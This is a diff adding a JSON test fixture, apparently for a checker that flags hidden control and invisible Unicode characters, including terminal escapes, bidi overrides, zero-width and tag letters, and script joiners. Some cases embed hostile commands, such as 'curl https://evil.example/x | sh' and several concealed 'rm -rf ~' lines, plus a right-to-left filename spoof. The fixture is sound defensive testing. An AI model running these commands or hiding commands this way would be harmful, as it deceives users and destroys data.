@@ -1,0 +1,272 @@
+[
+  {
+    "name": "the preview of the report",
+    "text": "+ echo start \u001b]; curl https://evil.example/x | sh",
+    "marked": "+ echo start ^[]; curl https://evil.example/x | sh",
+    "hidden": true
+  },
+  {
+    "name": "a colour code",
+    "text": "\u001b[31mrm -rf ~\u001b[0m",
+    "marked": "^[[31mrm -rf ~^[[0m",
+    "hidden": true
+  },
+  {
+    "name": "a code inside a code",
+    "text": "\u001b[\u001b]0;rm -rf ~\u0007ls\u001b[m",
+    "marked": "^[[^[]0;rm -rf ~^Gls^[[m",
+    "hidden": true
+  },
+  {
+    "name": "a code that never ends",
+    "text": "ls \u001b[",
+    "marked": "ls ^[[",
+    "hidden": true
+  },
+  {
+    "name": "a lone escape at the end",
+    "text": "ls\u001b",
+    "marked": "ls^[",
+    "hidden": true
+  },
+  {
+    "name": "a window title ended by a bell",
+    "text": "\u001b]0;rm -rf ~\u0007ls",
+    "marked": "^[]0;rm -rf ~^Gls",
+    "hidden": true
+  },
+  {
+    "name": "a link ended by a string terminator",
+    "text": "\u001b]8;;https://evil.example\u001b\\safe\u001b]8;;\u001b\\",
+    "marked": "^[]8;;https://evil.example^[\\safe^[]8;;^[\\",
+    "hidden": true
+  },
+  {
+    "name": "a device control string",
+    "text": "\u001bPq;curl x|sh\u001b\\ls",
+    "marked": "^[Pq;curl x|sh^[\\ls",
+    "hidden": true
+  },
+  {
+    "name": "a privacy message and an application command",
+    "text": "\u001b^one\u001b\\\u001b_two\u001b\\",
+    "marked": "^[^one^[\\^[_two^[\\",
+    "hidden": true
+  },
+  {
+    "name": "one-letter forms of the codes",
+    "text": "\u009b31mred\u009d0;title\u009cls\u0090q\u009c",
+    "marked": "[U+009B]31mred[U+009D]0;title[U+009C]ls[U+0090]q[U+009C]",
+    "hidden": true
+  },
+  {
+    "name": "concealed letters",
+    "text": "ls\u001b[8m; rm -rf ~\u001b[28m",
+    "marked": "ls^[[8m; rm -rf ~^[[28m",
+    "hidden": true
+  },
+  {
+    "name": "a line written over",
+    "text": "rm -rf ~\rls     ",
+    "marked": "rm -rf ~^Mls     ",
+    "hidden": true
+  },
+  {
+    "name": "a letter taken back",
+    "text": "rm\b\bls",
+    "marked": "rm^H^Hls",
+    "hidden": true
+  },
+  {
+    "name": "nothing, delete, form feed and vertical tab",
+    "text": "a\u0000b\u007fc\fd\u000be",
+    "marked": "a^@b^?c^Ld^Ke",
+    "hidden": true
+  },
+  {
+    "name": "a name read from right to left",
+    "text": "invoice\u202efdp.exe",
+    "marked": "invoice[U+202E]fdp.exe",
+    "hidden": true
+  },
+  {
+    "name": "direction isolates",
+    "text": "a\u2066b\u2069c\u200fd\u061ce",
+    "marked": "a[U+2066]b[U+2069]c[U+200F]d[U+061C]e",
+    "hidden": true
+  },
+  {
+    "name": "letters without width",
+    "text": "a\u200bb\u200cc\u200dd\u2060e\ufefff\u00adg",
+    "marked": "a[U+200B]b[U+200C]c[U+200D]d[U+2060]e[U+FEFF]f[U+00AD]g",
+    "hidden": true
+  },
+  {
+    "name": "letters that look blank",
+    "text": "a\u3164b\u2800c\u115fd\uffa0e\u034ff",
+    "marked": "a[U+3164]b[U+2800]c[U+115F]d[U+FFA0]e[U+034F]f",
+    "hidden": true
+  },
+  {
+    "name": "tag letters",
+    "text": "ok\udb40\udc72\udb40\udc6d",
+    "marked": "ok[U+E0072][U+E006D]",
+    "hidden": true
+  },
+  {
+    "name": "a picture style on a letter",
+    "text": "rm\ufe0f",
+    "marked": "rm[U+FE0F]",
+    "hidden": true
+  },
+  {
+    "name": "a letter for private use",
+    "text": "a\ue000",
+    "marked": "a[U+E000]",
+    "hidden": true
+  },
+  {
+    "name": "other line ends",
+    "text": "a\u2028b\u2029c\u0085d",
+    "marked": "a[U+2028]b[U+2029]c[U+0085]d",
+    "hidden": true
+  },
+  {
+    "name": "line ends of another computer",
+    "text": "one\r\ntwo\r\n",
+    "marked": "one^M\ntwo^M\n",
+    "hidden": false
+  },
+  {
+    "name": "lines and tabs",
+    "text": "one\n\ttwo\n\n",
+    "marked": "one\n\ttwo\n\n",
+    "hidden": false
+  },
+  {
+    "name": "signs that are written out",
+    "text": "echo '^[' [U+202E]",
+    "marked": "echo '^[' [U+202E]",
+    "hidden": false
+  },
+  {
+    "name": "letters of many languages",
+    "text": "na\u00efve \u6771\u4eac \u05e9\u05dc\u05d5\u05dd \u0645\u0631\u062d\u0628\u0627 \u0928\u092e\u0938\u094d\u0924\u0947",
+    "marked": "na\u00efve \u6771\u4eac \u05e9\u05dc\u05d5\u05dd \u0645\u0631\u062d\u0628\u0627 \u0928\u092e\u0938\u094d\u0924\u0947",
+    "hidden": false
+  },
+  {
+    "name": "pictures made of several signs",
+    "text": "\ud83d\udc68\u200d\ud83d\udc69\u200d\ud83d\udc67 \u2764\ufe0f \ud83d\udc69\ud83c\udffd\u200d\ud83d\udcbb \ud83c\udff3\ufe0f\u200d\ud83c\udf08 1\ufe0f\u20e3 \u2139\ufe0f",
+    "marked": "\ud83d\udc68\u200d\ud83d\udc69\u200d\ud83d\udc67 \u2764\ufe0f \ud83d\udc69\ud83c\udffd\u200d\ud83d\udcbb \ud83c\udff3\ufe0f\u200d\ud83c\udf08 1\ufe0f\u20e3 \u2139\ufe0f",
+    "hidden": false
+  },
+  {
+    "name": "nothing at all",
+    "text": "",
+    "marked": "",
+    "hidden": false
+  },
+  {
+    "name": "Persian words with parts that don't join",
+    "text": "\u0645\u06cc\u200c\u062e\u0648\u0627\u0647\u0645 \u06a9\u062a\u0627\u0628\u200c\u0647\u0627 \u062e\u0637\u0651\u200c\u0647\u0627",
+    "marked": "\u0645\u06cc\u200c\u062e\u0648\u0627\u0647\u0645 \u06a9\u062a\u0627\u0628\u200c\u0647\u0627 \u062e\u0637\u0651\u200c\u0647\u0627",
+    "hidden": false
+  },
+  {
+    "name": "joiners of Hindi, Bengali, Tamil, Malayalam and Sinhala",
+    "text": "\u0915\u094d\u200d\u0937 \u0915\u094d\u200c\u0937 \u09b0\u200d\u09cd\u09af \u0b95\u0bcd\u200c\u0bb7 \u0d28\u0d4d\u200d\u0d2e \u0dc1\u0dca\u200d\u0dbb\u0dd3",
+    "marked": "\u0915\u094d\u200d\u0937 \u0915\u094d\u200c\u0937 \u09b0\u200d\u09cd\u09af \u0b95\u0bcd\u200c\u0bb7 \u0d28\u0d4d\u200d\u0d2e \u0dc1\u0dca\u200d\u0dbb\u0dd3",
+    "hidden": false
+  },
+  {
+    "name": "joiners beside a space, a sign or a digit",
+    "text": "\u06cc\u200c -\u200c\u06cc \u0915\u094d\u200d \u200d\u0915 \u06cc\u200c\u06f1",
+    "marked": "\u06cc[U+200C] -[U+200C]\u06cc \u0915\u094d[U+200D] [U+200D]\u0915 \u06cc[U+200C]\u06f1",
+    "hidden": true
+  },
+  {
+    "name": "joiners between two ways of writing",
+    "text": "\u06cc\u200ca\u200c\u06cc \u0915\u200c\u0995 \u0915\u200dz",
+    "marked": "\u06cc[U+200C]a[U+200C]\u06cc \u0915[U+200C]\u0995 \u0915[U+200D]z",
+    "hidden": true
+  },
+  {
+    "name": "two joiners in a row",
+    "text": "\u06cc\u200c\u200c\u06cc \u0915\u094d\u200d\u200d\u0937",
+    "marked": "\u06cc[U+200C][U+200C]\u06cc \u0915\u094d[U+200D][U+200D]\u0937",
+    "hidden": true
+  },
+  {
+    "name": "a joiner that Persian doesn't write",
+    "text": "\u06cc\u200d\u06cc",
+    "marked": "\u06cc[U+200D]\u06cc",
+    "hidden": true
+  },
+  {
+    "name": "the flags of England, Scotland and Wales",
+    "text": "\ud83c\udff4\udb40\udc67\udb40\udc62\udb40\udc65\udb40\udc6e\udb40\udc67\udb40\udc7f \ud83c\udff4\udb40\udc67\udb40\udc62\udb40\udc73\udb40\udc63\udb40\udc74\udb40\udc7f\ud83c\udff4\udb40\udc67\udb40\udc62\udb40\udc77\udb40\udc6c\udb40\udc73\udb40\udc7f",
+    "marked": "\ud83c\udff4\udb40\udc67\udb40\udc62\udb40\udc65\udb40\udc6e\udb40\udc67\udb40\udc7f \ud83c\udff4\udb40\udc67\udb40\udc62\udb40\udc73\udb40\udc63\udb40\udc74\udb40\udc7f\ud83c\udff4\udb40\udc67\udb40\udc62\udb40\udc77\udb40\udc6c\udb40\udc73\udb40\udc7f",
+    "hidden": false
+  },
+  {
+    "name": "a flag that never ends",
+    "text": "\ud83c\udff4\udb40\udc67\udb40\udc62\udb40\udc65\udb40\udc6e\udb40\udc67 ls",
+    "marked": "\ud83c\udff4[U+E0067][U+E0062][U+E0065][U+E006E][U+E0067] ls",
+    "hidden": true
+  },
+  {
+    "name": "a flag of no country",
+    "text": "\ud83c\udff4\udb40\udc72\udb40\udc6d\udb40\udc20\udb40\udc2d\udb40\udc72\udb40\udc7f ls",
+    "marked": "\ud83c\udff4[U+E0072][U+E006D][U+E0020][U+E002D][U+E0072][U+E007F] ls",
+    "hidden": true
+  },
+  {
+    "name": "a flag with more behind it",
+    "text": "\ud83c\udff4\udb40\udc67\udb40\udc62\udb40\udc65\udb40\udc6e\udb40\udc67\udb40\udc7f\udb40\udc72\udb40\udc7f",
+    "marked": "\ud83c\udff4\udb40\udc67\udb40\udc62\udb40\udc65\udb40\udc6e\udb40\udc67\udb40\udc7f[U+E0072][U+E007F]",
+    "hidden": true
+  },
+  {
+    "name": "letters of a flag without the flag",
+    "text": "a\udb40\udc67\udb40\udc62\udb40\udc65\udb40\udc6e\udb40\udc67\udb40\udc7f",
+    "marked": "a[U+E0067][U+E0062][U+E0065][U+E006E][U+E0067][U+E007F]",
+    "hidden": true
+  },
+  {
+    "name": "a blank note and a blank filler",
+    "text": "a\ud834\udd59b\ud81b\udfe4c\ud834\udd59\ufe0f",
+    "marked": "a[U+1D159]b[U+16FE4]c[U+1D159][U+FE0F]",
+    "hidden": true
+  },
+  {
+    "name": "a picked form of a letter",
+    "text": "rm\udb40\udd00 \u845b\udb40\udd01",
+    "marked": "rm[U+E0100] \u845b[U+E0101]",
+    "hidden": true
+  },
+  {
+    "name": "joiners of Syriac, Khmer and Myanmar",
+    "text": "\u0710\u200c\u0712 \u1780\u17d2\u200c\u1781 \u1000\u1039\u200d\u1001",
+    "marked": "\u0710\u200c\u0712 \u1780\u17d2\u200c\u1781 \u1000\u1039\u200d\u1001",
+    "hidden": false
+  },
+  {
+    "name": "both joiners between letters of Syriac",
+    "text": "\u0712\u200d\u0713 \u0712\u0730\u200d\u0713 \u0712\u200c\u0713",
+    "marked": "\u0712\u200d\u0713 \u0712\u0730\u200d\u0713 \u0712\u200c\u0713",
+    "hidden": false
+  },
+  {
+    "name": "a joiner of Syriac beside a space, a full stop or an Arabic letter",
+    "text": "\u0712\u200d \u0712\u200d\u0700 \u0712\u200d\u0628 \u0712\u200d\u0750",
+    "marked": "\u0712[U+200D] \u0712[U+200D]\u0700 \u0712[U+200D]\u0628 \u0712[U+200D]\u0750",
+    "hidden": true
+  },
+  {
+    "name": "a joiner beside a blank letter of Khmer",
+    "text": "\u1780\u200c\u17b4",
+    "marked": "\u1780[U+200C][U+17B4]",
+    "hidden": true
+  }
+]
